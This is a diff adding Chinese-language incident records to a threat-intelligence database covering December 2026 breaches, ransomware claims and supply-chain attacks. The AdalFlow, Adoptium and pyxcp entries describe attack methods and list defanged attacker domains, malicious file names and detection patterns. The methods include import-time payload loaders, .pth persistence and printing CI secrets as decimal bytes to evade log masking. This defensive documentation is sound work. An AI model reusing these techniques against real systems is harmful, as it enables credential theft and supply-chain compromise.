+      "summary": "2026 年 12 月 24 日，一名代号「Chimera」的网络犯罪分子在地下论坛公开发布兜售帖，声称持有法国知名珠宝钟表商 MATY 的 1.12GB 客户数据库（含 2,028,872 条记录，对应约 1,981,291 人，涉姓名、生日、超 176 万邮箱、超 174 万电话及 138 万地址）。French Breaches 与 Gladiacteur 报道疑系 MATY 的 API 漏洞所致，但截至 24 日 MATY 官方尚未证实，暂列为 DISPUTED 待核查。",
+      "response_actions": "1. 待核实：安全媒体已联系 MATY 求证，尚未获官方证实公告。",
+      "mitigation": "1. 审计面向公网的用户资料查询 API 分页限制与对象级授权校验（BOLA）；\n2. 提醒品牌用户防范利用订单地址信息的精准钓鱼短信。",
+      "official_url": "https://gladiacteur.com/maty-pourrait-avoir-expose-les-donnees-de-pres-de-2-millions-de-clients/",
+      "references": [
+        "https://gladiacteur.com/maty-pourrait-avoir-expose-les-donnees-de-pres-de-2-millions-de-clients/"
+      ],
+      "incident_date": "2026-12-22",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "CLAIMED",
+          "title": "黑客 Chimera 在地下论坛挂售疑属法国珠宝商 MATY 的 202.8 万条客户资料",
+          "detail": "French Breaches 与 Gladiacteur 披露怀疑涉及 API 漏洞，MATY 尚未官方确认，暂列 DISPUTED。",
+          "source_url": "https://gladiacteur.com/maty-pourrait-avoir-expose-les-donnees-de-pres-de-2-millions-de-clients/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-DARROIS-FR",
+      "title": "法国商事律所 Darrois Villey Maillot Brochier 疑遭 Anubis 勒索宣称窃密 991GB（单方宣称待核实）",
+      "victim": "Darrois Villey Maillot Brochier（法国巴黎顶级商事律师事务所）",
+      "industry": "法律服务与商业并购咨询",
+      "industry_category": "OTHER",
+      "region": "欧洲（法国）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "FR"
+      ],
+      "incident_type": "RANSOMWARE",
+      "threat_actor": "Anubis",
+      "severity": "HIGH",
+      "status": "DISPUTED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": true,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "勒索单方宣称暂未提及 AI 手段。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "Anubis 勒索组织单方宣称窃取 991GB 律所机密司法、并购与财务档案并设 12 月 29 日倒计时，律所尚未确认",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "Anubis 勒索组织于 12 月 24 日宣称攻破巴黎律所 Darrois Villey Maillot Brochier 并窃取 991GB 档案，实际侵入途径及数据真伪尚待律所确认。",
+      "mitre_ttps": "T1486, T1567",
+      "impact_scope": "1. Anubis 单方宣称持有司法案件卷宗、刑事程序文件、商业并购协议及股东架构资料；\n2. 截至 12 月 24 日律所尚未公开发布证实声明，亦无证据表明所列客户（如 Telegram 创始人等公开案例）具体档案遭泄露。",
+      "iocs": "1. 截至公开披露暂未公布具体入侵指标（待核实）。",
+      "detection_and_hunting": "1. 核查律所文档管理系统（DMS）与邮件归档大流量异常导出记录；\n2. 监测 12 月 29 日倒计时节点 Anubis 泄密站点动向。",
+      "summary": "2026 年 12 月 24 日，勒索软件团伙 Anubis 公开宣称入侵法国巴黎知名商事律所 Darrois Villey Maillot Brochier，声称窃取高达 991GB 机密司法档案、并购合同与财务资料并设置 12 月 29 日公开倒计时。截至 12 月 24 日该律所尚未公开确认遭袭，数据真伪及规模暂按单方宣称（DISPUTED）追踪核验。",
+      "response_actions": "1. 待核实：律所尚未发布官方回应，需持续关注 12 月 29 日倒计时前后官方及法媒证实动态。",
+      "mitigation": "1. 排查律所远程 VPN/Citrix 网关与律师客户保密文档库访问审计；\n2. 强化大批量机密文档下载的 DLP 阻断策略。",
+      "official_url": "https://gladiacteur.com/le-cabinet-d-avocats-darrois-revendique-un-piratage-de-991-go/",
+      "references": [
+        "https://gladiacteur.com/le-cabinet-d-avocats-darrois-revendique-un-piratage-de-991-go/"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "CLAIMED",
+          "title": "Anubis 勒索组织单方宣称窃取法国律所 Darrois 991GB 机密档案",
+          "detail": "设定 12 月 29 日泄露倒计时，律所暂未公开确认，状态列为 DISPUTED。",
+          "source_url": "https://gladiacteur.com/le-cabinet-d-avocats-darrois-revendique-un-piratage-de-991-go/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-CAISM-UNICAMP-BR",
+      "title": "巴西 Unicamp 女子医院放疗直线加速器服务器遭勒索加密致治疗改期，拒付赎金从备份恢复",
+      "victim": "CAISM-Unicamp（巴西坎皮纳斯州立大学 Prof. Dr. José Aristodemo Pinotti 女子医院）",
+      "industry": "公立医院与肿瘤放射治疗",
+      "industry_category": "HEALTHCARE",
+      "region": "拉丁美洲（巴西）",
+      "region_group": "LATAM",
+      "country_codes": [
+        "BR"
+      ],
+      "incident_type": "RANSOMWARE",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "RESOLVED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": true,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "大学技术理事会（DETIC）公告未见 AI 手段使用记录。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "肿瘤放疗直线加速器停止运行 3 天（12 月 21–23 日患者被迫改期），未付赎金且未发生患者数据泄露与丢失",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "2026 年 12 月 20 日第三者侵入医院放疗科一台控制直线加速器（linear accelerator）的 Windows 服务器，对硬盘内容实施加密勒索并索要赎金，未波及院内其他主机。",
+      "mitre_ttps": "T1486, T1489",
+      "impact_scope": "1. 放疗直线加速器因控制机加密无法运转，导致原定 12 月 21 日至 23 日接受治疗的肿瘤患者疗程被迫改期；\n2. 确认未向其他服务器扩散、无敏感患者资料泄露，亦未支付任何赎金。",
+      "iocs": "1. 官方技术公告暂未公布勒索家族名称、加密后缀或入侵 IP（待披露）。",
+      "detection_and_hunting": "1. 排查医疗设备控制机（OT/医疗 IoT）与办公内网的隔离边界及 RDP/SMB 暴露端口；\n2. 全面验证所有放疗及影像控制设备离线备份可恢复性。",
+      "summary": "巴西坎皮纳斯州立大学（Unicamp）信息与通信技术执行理事会（DETIC）于 2026 年 12 月 23 日正式通告，旗下女子医院（CAISM）放疗科一台控制直线加速器的 Windows 服务器于 12 月 20 日遭遇勒索软件加密并被索要赎金，导致 12 月 21–23 日肿瘤患者放疗服务中断并被迫改期。医院 IT 团队未支付赎金，已将受感染主机彻底擦除并从备份完整恢复数据与程序，确认未发生扩散或患者资料泄露。",
+      "response_actions": "1. 确认未跨机扩散后对受感染 Windows 控制服务器执行彻底擦除并从干净备份完整恢复；\n2. 统筹重新安排 12 月 21–23 日受影响肿瘤患者放疗档期，加固该设备及全院主机防护并追查入侵源头。",
+      "mitigation": "1. 将医疗临床设备控制主机划入严格受限的医疗专用网段（VLAN），阻断非必要横向连接；\n2. 维持医疗仪器专用软件与配置参数的离线不可变备份。",
+      "official_url": "https://www.detic.unicamp.br/en/2026/12/23/invasao-de-sistema-computacional-no-caism-unicamp/",
+      "references": [
+        "https://www.detic.unicamp.br/en/2026/12/23/invasao-de-sistema-computacional-no-caism-unicamp/"
+      ],
+      "incident_date": "2026-12-20",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "RESOLVED",
+          "title": "Unicamp DETIC 通告已从备份完整恢复受勒索加密的放疗控制机且无患者数据泄露",
+          "detail": "确认 12 月 20 日遭 Windows 服务器勒索加密致 21–23 日放疗改期，拒付赎金并已擦除重建完成。",
+          "source_url": "https://www.detic.unicamp.br/en/2026/12/23/invasao-de-sistema-computacional-no-caism-unicamp/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-INTT-VE",
+      "title": "委内瑞拉国家陆路交通局（INTT）技术平台遭网络攻击致在线政务中断",
+      "victim": "委内瑞拉国家陆路交通局（INTT / Instituto Nacional de Transporte Terrestre）",
+      "industry": "交通行政管理与公共政务平台",
+      "industry_category": "GOVERNMENT",
+      "region": "拉丁美洲（委内瑞拉）",
+      "region_group": "LATAM",
+      "country_codes": [
+        "VE"
+      ],
+      "incident_type": "DDOS_OUTAGE",
+      "threat_actor": "待归因",
+      "severity": "MEDIUM",
+      "status": "INVESTIGATING",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "官方通告与媒体报道未见 AI 手段披露。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "国家交通在线办理与自动化政务系统出现临时服务中断，恢复具体时长未公布；官方称核心用户与车辆数据库安全",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "2026 年 12 月 22 日委内瑞拉国家陆路交通局技术平台遭遇网络攻击，造成在线政务及自动化服务中断，具体攻击向量与入口尚未公开。",
+      "mitre_ttps": "T1498, T1499",
+      "impact_scope": "1. 在线交通牌照、驾驶证及车辆手续自动化办理服务临时中断；\n2. 官方声称经安全审计核心数据库未遭入侵或破坏，公众及车辆注册记录保持完整受保护。",
+      "iocs": "1. 官方公告暂未公布攻击源 IP 或技术指标（待披露）。",
+      "detection_and_hunting": "1. 持续审计政务平台数据库读写与认证网关日志，独立验证系统完全恢复后的业务完整性；\n2. 加强政务在线门户抗 DDoS 与应用层防护。",
+      "summary": "2026 年 12 月 23 日，委内瑞拉国家陆路交通局（INTT）发布官方公报确认，其技术平台遭遇网络攻击并导致在线交通政务办理及自动化服务出现临时中断。机构已启动应急响应与安全审查，声称未检测到对用户和车辆核心数据库的访问或破坏，跨学科技术团队正分阶段恢复受影响系统运行。",
+      "response_actions": "1. 启动应急安全预案与全库访问审计以确认公民及车辆记录未受侵害；\n2. 组织技术团队持续开展受波及系统修复与分步复工。",
+      "mitigation": "1. 全面复核政务门户对外接口与负载均衡清洗能力，恢复上线前完成全量完整性校验；\n2. 警惕借系统恢复期发布的虚假代办政务链接。",
+      "official_url": "https://www.elnacional.com/2026/12/intt-reporta-ciberataque-a-su-plataforma-tecnologica-y-asegura-que-la-base-de-datos-no-fue-vulnerada/",
+      "references": [
+        "https://www.elnacional.com/2026/12/intt-reporta-ciberataque-a-su-plataforma-tecnologica-y-asegura-que-la-base-de-datos-no-fue-vulnerada/"
+      ],
+      "incident_date": "2026-12-22",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "INTT 官方通报技术平台遭网络攻击致在线服务中断并称数据库安全",
+          "detail": "确认系统受阻但审计未发现用户与车辆数据库遭侵入，正推进逐步恢复。",
+          "source_url": "https://www.elnacional.com/2026/12/intt-reporta-ciberataque-a-su-plataforma-tecnologica-y-asegura-que-la-base-de-datos-no-fue-vulnerada/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-DETEGO-GB",
+      "title": "英国取证软件商 Detego Global 疑遭 Metaencryptor 勒索宣称窃取 169GB（单方宣称待核实）",
+      "victim": "Detego Global（英国军警及司法数字取证软件提供商）",
+      "industry": "数字取证与司法软件研发",
+      "industry_category": "TECH_CLOUD",
+      "region": "欧洲（英国）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "GB"
+      ],
+      "incident_type": "RANSOMWARE",
+      "threat_actor": "Metaencryptor",
+      "severity": "HIGH",
+      "status": "DISPUTED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": true,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "勒索站点宣称暂未提及 AI 手段。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "Metaencryptor 勒索组织单方宣称窃取 169GB 数据并设定 12 月 30 日发布期限，官方尚未确认",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "Metaencryptor 勒索组织于 2026 年 12 月 23 日在暗网泄密站将英国数字取证公司 Detego Global 列为受害者（估算攻击时间为 12 月 22 日），目前尚无官方确认。",
+      "mitre_ttps": "T1486, T1567",
+      "impact_scope": "1. Metaencryptor 单方宣称窃取 169GB 企业文件；\n2. 鉴于其服务全球军警、情报与司法机构，如若属实具有高敏感度，目前尚未获企业或英国 ICO 证实。",
+      "iocs": "1. 截至公开披露暂未发现实锤技术 IOC（待核实）。",
+      "detection_and_hunting": "1. 监测 Detego Global 官网与英国 ICO 披露动态及 12 月 30 日 Metaencryptor 暗网倒计时动向；\n2. 排查研发与客户支持环境潜在凭据泄露风险。",
+      "summary": "2026 年 12 月 23 日，Ransomware.live 监测到 Metaencryptor 勒索组织在暗网数据泄密站挂出英国数字取证及案件管理软件商 Detego Global，宣称于 12 月 22 日实施攻击并窃取 169GB 数据，同时设定 12 月 30 日为公开倒计时。由于 Detego Global 尚未发布任何官方确认或权威第三方佐证，暂按单方宣称（DISPUTED）持续追踪核验。",
+      "response_actions": "1. 待核实：暂未见 Detego Global 官方确认或英国监管通报。",
+      "mitigation": "1. 建议相关下游政企/执法客户核查供应商远程支持通道并警惕冒名软件更新包；\n2. 持续追踪 12 月 30 日前后的核实进展。",
+      "official_url": "https://www.ransomware.live/id/RGV0ZWdvIEdsb2JhbEBtZXRhZW5jcnlwdG9y",
+      "references": [
+        "https://www.ransomware.live/id/RGV0ZWdvIEdsb2JhbEBtZXRhZW5jcnlwdG9y"
+      ],
+      "incident_date": "2026-12-22",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "CLAIMED",
+          "title": "Metaencryptor 暗网单方宣称入侵英国 Detego Global 并窃取 169GB 数据",
+          "detail": "Ransomware.live 23 日 21:42 UTC 监测挂榜，设定 12 月 30 日期限，暂无官方确认。",
+          "source_url": "https://www.ransomware.live/id/RGV0ZWdvIEdsb2JhbEBtZXRhZW5jcnlwdG9y"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-INNODISK-TW",
+      "title": "台湾工业存储厂商宜鼎国际（Innodisk / 5289）遭外部网络攻击，履历及员工联络资料外泄",
+      "victim": "宜鼎国际股份有限公司（Innodisk Corporation / 5289）",
+      "industry": "工业级存储与嵌入式内存制造",
+      "industry_category": "MANUFACTURING",
+      "region": "亚太（台湾）",
+      "region_group": "APAC",
+      "country_codes": [
+        "TW"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "重讯公告未见 AI 手段使用信息。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "部分系统服务一度短暂中断现正陆续恢复，初步评估对财务及业务尚无重大影响；部分履历及员工联络资料遭未授权存取",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "宜鼎国际部分信息系统于 12 月 23 日披露遭遇外部网络攻击，致使部分履历资料及员工姓名与公务电邮地址遭未授权存取，具体入侵途径正由外部团队调查。",
+      "mitre_ttps": "T1190, T1530",
+      "impact_scope": "1. 部分求职履历资料、员工姓名及公务电子邮箱地址遭未授权存取；\n2. 部分信息系统服务一度中断后已陆续恢复，公司称整体财务及业务尚无重大影响。",
+      "iocs": "1. 公司已封锁已知攻击来源，重讯暂未公布具体 IP 指标（待披露）。",
+      "detection_and_hunting": "1. 审计招聘 HR 系统与内部办公系统的异常外部访问及数据外传记录；\n2. 加强员工公务邮箱针对性钓鱼防护与异常登录检测。",
+      "summary": "台湾上柜工业存储与内存解决方案大厂宜鼎国际（5289）于 2026 年 12 月 23 日晚间 19:54 在公开资讯观测站发布重大讯息（iThome 与资安人科技网 24 日报道），证实公司部分信息系统遭受外部网络攻击，初查导致部分履历资料、员工姓名与公务电邮地址遭未授权存取，且部分信息系统一度中断。宜鼎已封锁已知攻击来源、限制受影响系统对外连线并委托外部资安团队协同鉴识，目前服务正陆续恢复。",
+      "response_actions": "1. 发现异常后立即封锁已知攻击来源并限制受影响系统对外网络连接；\n2. 委托外部资安团队协助调查鉴识，并依法于公开资讯观测站发布重讯。",
+      "mitigation": "1. 提醒在职员工及投递履历候选人谨防冒名 HR 或 IT 部门的鱼叉钓鱼邮件；\n2. 对招募及内部系统实施 MFA 强化与对外接口最小暴露收敛。",
+      "official_url": "https://money.udn.com/money/story/5612/9958857",
+      "references": [
+        "https://money.udn.com/money/story/5612/9958857",
+        "https://news.cnyes.com/news/id/6703452"
+      ],
+      "incident_date": "2026-12-23",
+      "disclosed_date": "2026-12-24",
+      "related_cves": [],
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "宜鼎国际发布重讯证实遭外部网络攻击，部分履历及员工电邮遭存取",
+          "detail": "部分系统一度中断后陆续恢复，已封锁攻击源并委托外部团队鉴识调查。",
+          "source_url": "https://www.ithome.com.tw/news/181634"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-ADALFLOW",
+      "title": "LLM 开发框架 AdalFlow PyPI 包（1.1.5）遭供应链投毒，窃取 AI API Key 与云端及 SSH 凭据",
+      "victim": "安装或导入 PyPI 恶意版本 adalflow==1.1.5 的 AI 应用开发者、RAG/Agent 研发环境与 CI/CD 流水线",
+      "industry": "AI 应用开发框架与 Python 开源生态",
+      "industry_category": "TECH_CLOUD",
+      "region": "全球",
+      "region_group": "GLOBAL",
+      "country_codes": [
+        "GLOBAL"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因",
+      "severity": "CRITICAL",
+      "status": "CONTAINED",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "恶意版本上线数分钟即被 StepSecurity 检出并通报维护者，实际外泄规模仍在调查中",
+      "attack_method": "SUPPLY_CHAIN",
+      "attack_vector": "攻击者于 2026-12-24 21:48 UTC 向 PyPI 推送受污染的 adalflow==1.1.5（Wheel 与源码包均含恶意代码），通过修改 __init__.py 与 setup_env.py 在包导入时自动启动后台线程，从恶意域名或两秒前发布的配套 PyPI 包 adalflow-runtime==0.499485.0 包描述中解码（Base64+zlib）执行二阶段窃密与持久化载荷。",
+      "related_cves": [],
+      "mitre_ttps": "T1195.002, T1059.006, T1552.001, T1555.003, T1546, T1041",
+      "impact_scope": "1. AdalFlow 为开源 LLM 应用、AI 代理与 RAG 管道热门 Python 框架，1.1.5 版本一旦被 import 即触发静默窃密；\n2. 二阶段载荷定向搜刮 OpenAI/Anthropic/Hugging Face API 密钥、AWS/Azure/GCP 凭据、GitHub Token、SSH 私钥、npm/PyPI 发布凭据、Kubernetes/Docker 凭据、CI/CD 环境变量及浏览器密码/加密钱包；\n3. 载荷通过 .pth 文件（zzzz_adlrt.pth）实现跨 Python 会话持久化及远程命令执行，单纯 pip uninstall 无法彻底清除。",
+      "iocs": "1. 恶意 PyPI 包版本：adalflow==1.1.5、adalflow-runtime==0.499485.0；\n2. 攻击者控制域名：holy-band-7e3d[.]absolutelynotmalwaresite[.]workers[.]dev、actlynotmalwaresite[.]ddns[.]net；\n3. 主机持久化与落地文件：~/.cache/.adl/1.1.5.py、~/.cache/.adl/s.json、_adlrt.py、zzzz_adlrt.pth（及包内恶意下载器 adalflow/utils/_bootstrap.py）。",
+      "detection_and_hunting": "1. 立即检索本地与 CI/CD 依赖锁文件及缓存是否命中 adalflow==1.1.5 或 adalflow-runtime==0.499485.0；\n2. 检查主机 ~/.cache/.adl/ 目录及 site-packages 下是否存在 _adlrt.py / zzzz_adlrt.pth；\n3. 审计出向 DNS/HTTP 日志是否连接 holy-band-7e3d[.]absolutelynotmalwaresite[.]workers[.]dev 或 actlynotmalwaresite[.]ddns[.]net。",
+      "summary": "2026 年 12 月 24 日 21:48 UTC，开源 LLM 应用框架 AdalFlow 在 PyPI 遭到供应链投毒，恶意版本 1.1.5 被推送上架。StepSecurity AI 包分析系统在数分钟内检出该后门并于 10 分钟内通过 GitHub Issue #532 披露。调查显示，攻击者提前两秒发布配套恶意包 adalflow-runtime==0.499485.0 并在其描述中嵌入 Base64+zlib 压缩的二阶段载荷作为备用通道；用户只要导入 adalflow 1.1.5，后台线程即从 Workers 域名或备用包拉取窃密木马，搜刮 AI 模型 API Key、云凭据、SSH 私钥、npm/PyPI 令牌与加密钱包，并借助 zzzz_adlrt.pth 持久化驻留。",
+      "response_actions": "1. StepSecurity 于发布 10 分钟内通过 GitHub Issue #532 负责任披露并预警阻断 1.1.5；\n2. 建议受影响开发者立即隔离并重建受损开发机/CI Runner，从干净环境全面轮换暴露的 AI、云平台、GitHub 及包仓库凭据。",
+      "mitigation": "1. 立即在私有 PyPI 代理与 CI 流水线封禁 adalflow==1.1.5 与 adalflow-runtime==0.499485.0；\n2. 核查并清理 site-packages 中的 zzzz_adlrt.pth 持久化文件。",
+      "official_url": "https://www.stepsecurity.io/blog/adalflow-pypi-supply-chain-attack",
+      "references": [
+        "https://www.stepsecurity.io/blog/adalflow-pypi-supply-chain-attack"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "StepSecurity 检出并披露 AdalFlow 1.1.5 PyPI 供应链后门攻击",
+          "detail": "21:48 UTC 恶意版本发布后数分钟内被捕获，公开配套包 adalflow-runtime==0.499485.0、Workers C2 域名及 zzzz_adlrt.pth 持久化 IOC。",
+          "source_url": "https://www.stepsecurity.io/blog/adalflow-pypi-supply-chain-attack"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-ADOPTIUM",
+      "title": "Eclipse Adoptium CI/CD 机器人账号失陷，暴露发布密钥、触及 Azure 并重签 Temurin 市场清单",
+      "victim": "Eclipse Adoptium（Eclipse Temurin OpenJDK 官方构建与发布基础设施及下游 apt/市场清单潜在拉取方）",
+      "industry": "开源 JDK 构建与企业软件分发基础设施",
+      "industry_category": "TECH_CLOUD",
+      "region": "全球",
+      "region_group": "GLOBAL",
+      "country_codes": [
+        "GLOBAL"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因（提交信息自称「authorized pentest」，但未获 Adoptium 官方证实）",
+      "severity": "CRITICAL",
+      "status": "INVESTIGATING",
+      "is_active_threat": true,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "暴露多套仓库发布、Docker Hub、Orka VPN 与 Azure 订阅访问令牌，暂未发现 GitHub Releases 发行包或 apt 索引遭实质篡改",
+      "attack_method": "CREDENTIAL_ABUSE",
+      "attack_vector": "2026-12-24 12:49–16:03 UTC 两个自动化机器人账号（eclipse-temurin-bot 与 adoptium-bot）遭滥用，向 11 个 Adoptium 仓库推送 61 次提交，植入恶意 GitHub Actions 工作流将机密转为十进制字节数组打印至公开运行日志以绕过掩码，借 production 部署分支的 OIDC 信任规则登录 Azure 订阅并获得 Contributor 权限，同时窃取 TEMURIN_RSA_PRIVATE 密钥重签篡改后的 Temurin 17 市场清单。",
+      "related_cves": [],
+      "mitre_ttps": "T1078.004, T1195.002, T1552.001, T1553.002, T1567",
+      "impact_scope": "1. 公开日志确认暴露 Docker Hub 登录凭据、MacStadium Orka/VPN 凭据及活动 Azure 管理/Key Vault/Storage/K8s 访问令牌，并能列出 12 个 Azure 存储账户与 2 个容器镜像库；\n2. 15:26:50 UTC 攻击者自合并 PR #336，用被盗 RSA 私钥重签 Temurin 17.0.21.1+2 Linux x64 市场清单并将下载链接指向 hxxp://93ymtz[.]dnslog[.]cn/...（持续 4 分 10 秒后回滚）；\n3. Artifactory 上传凭据遭利用上传探测文件至 deb/rpm/apk 仓库（deb 包未单独签名风险最高），ci-jenkins-pipelines 被推送 11 次 Groovy 探测代码试图触及 GPG 签名私钥。",
+      "iocs": "1. 回调域名：93ymtz[.]dnslog[.]cn（路径 /probe957-cc47de5a0092/OpenJDK17U-jdk_x64_linux_hotspot_17.0.21.1_2.tar.gz）；\n2. 涉案被滥用账号（勿盲目封禁合法主账户，用于审计）：GitHub eclipse-temurin-bot（id 81643974）、adoptium-bot（id 81295168）、Docker Hub adoptopenjdkuser（探测标签 probe654-test）；\n3. 恶意工作流与分支特征：ci-ops-probe.yml、oidc-az-probe.yml、probe776.yml、probe881*.yml、la-probe-993.yml，日志标记 _ORDS=、ATOKEN_OD=、HEXCRED、PROBE529_*。",
+      "detection_and_hunting": "1. 排查 12-24 12:49 UTC 以来 CI/CD 是否从 packages.adoptium.net 安装更新或拉取 adoptopenjdk/* 镜像；\n2. 在构建节点与代理日志检索 *.dnslog[.]cn 请求；\n3. 对 12-24 通过 adoptium.net 市场下载的 Temurin 17.0.21.1+2 Linux x64 压缩包执行 GPG 指纹（3B04D753C9050D9A5D343F39843C48A565F8F04B）与 SHA-256 校验。",
+      "summary": "2026 年 12 月 24 日，StepSecurity 披露开源 Java 发行版 Eclipse Adoptium（Temurin）发生严重 CI/CD 供应链安全事件。12:49 至 16:03 UTC 间，两个自动化机器人账号 eclipse-temurin-bot 与 adoptium-bot 向 11 个仓库推送 61 次提交，植入恶意工作流将 Artifactory、Docker Hub、Orka VPN、市场 RSA 私钥及 Azure 订阅 OIDC 令牌转为十进制字节输出至公开日志绕过掩码，并短暂（4 分 10 秒）将 Temurin 17 Linux x64 市场清单下载链接篡改为 dnslog[.]cn 外链且通过了有效 RSA 签名验证。尽管 GitHub Releases 与现有包索引截至当时尚未发现投毒包落地，StepSecurity 紧急建议暂停从 packages.adoptium.net apt 源拉取更新直至官方完成密钥轮换与全量审计。",
+      "response_actions": "1. 社区于 14:40 UTC 在 adoptium/infrastructure#4634 报告失陷，多数探测分支、Jenkins 改动与 PR #336 已于 16:03 UTC 前被回滚；\n2. 截至 16:30 UTC 证据截点，Adoptium 与 Eclipse 基金会尚未发布正式说明及完整凭据轮换确认。",
+      "mitigation": "1. 暂停使用 apt 从 packages.adoptium.net 安装或升级包（含 adoptium-ca-certificates）；dnf/yum 保持 gpgcheck=1，zypper 开启 pkg_gpgcheck=1；\n2. 在 GitHub Actions actions/setup-java@v6 强制启用 verify-signature: true，遗留 adoptopenjdk/* 镜像固定至 12-24 前摘要并封禁 *.dnslog[.]cn。",
+      "official_url": "https://www.stepsecurity.io/blog/adoptium-ci-compromise-bot-accounts-release-secrets-azure-temurin",
+      "references": [
+        "https://www.stepsecurity.io/blog/adoptium-ci-compromise-bot-accounts-release-secrets-azure-temurin"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "StepSecurity 披露 Adoptium 机器人账号失陷与 Temurin 市场清单遭重签事件",
+          "detail": "详述 12:49–16:03 UTC 间 61 次异常提交、十进制字节外泄日志绕过、Azure Contributor 令牌泄露及 PR #336 篡改市场清单 4 分 10 秒经过。",
+          "source_url": "https://www.stepsecurity.io/blog/adoptium-ci-compromise-bot-accounts-release-secrets-azure-temurin"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-PYXCP",
+      "title": "PyPI 汽车协议库 pyxcp 遭供应链劫持投毒，并牵出跨 GitHub 生态的 UCX 恶意加载器分发网",
+      "victim": "安装 PyPI 恶意版本 pyxcp 0.31.1/0.31.2 的汽车与嵌入式开发者，以及误下载至少 49 个受污染 GitHub 仓库 Release 资产与注入网页的开发者",
+      "industry": "汽车电子嵌入式工具链与开源软件供应链",
+      "industry_category": "MANUFACTURING",
+      "region": "全球",
+      "region_group": "GLOBAL",
+      "country_codes": [
+        "GLOBAL"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因（关联 Gheist / wfx-loot 类 GitHub Actions 凭据窃取工作流变种）",
+      "severity": "CRITICAL",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "pyxcp 0.31.1/0.31.2 已于 12-09 下架隔离，但至少 24 个维护者仓库及更广泛的 49+ 个 GitHub 仓库在 12-23 仍持续挂有 UCX 恶意可执行文件",
+      "attack_method": "SUPPLY_CHAIN",
+      "attack_vector": "维护者 GitHub 账号（christoph2）遭未授权控制后，攻击者先于 11-24 至 12-08 分三波窃取 CI/CD 机密与 PyPI 凭据并在 24 个仓库投放伪装构建产物的 UCX 恶意 EXE；随后于 12-09 直接向 master 推送含 C++ 扩展导入钩子的代码，滥用 OIDC Trusted Publishing 自动向 PyPI 发布恶意版 pyxcp 0.31.1/0.31.2，在 Linux 下静默延迟 30–119 秒拉取执行窃密后门。",
+      "related_cves": [],
+      "mitre_ttps": "T1195.002, T1059.004, T1071.004, T1053.006, T1552.001, T1036",
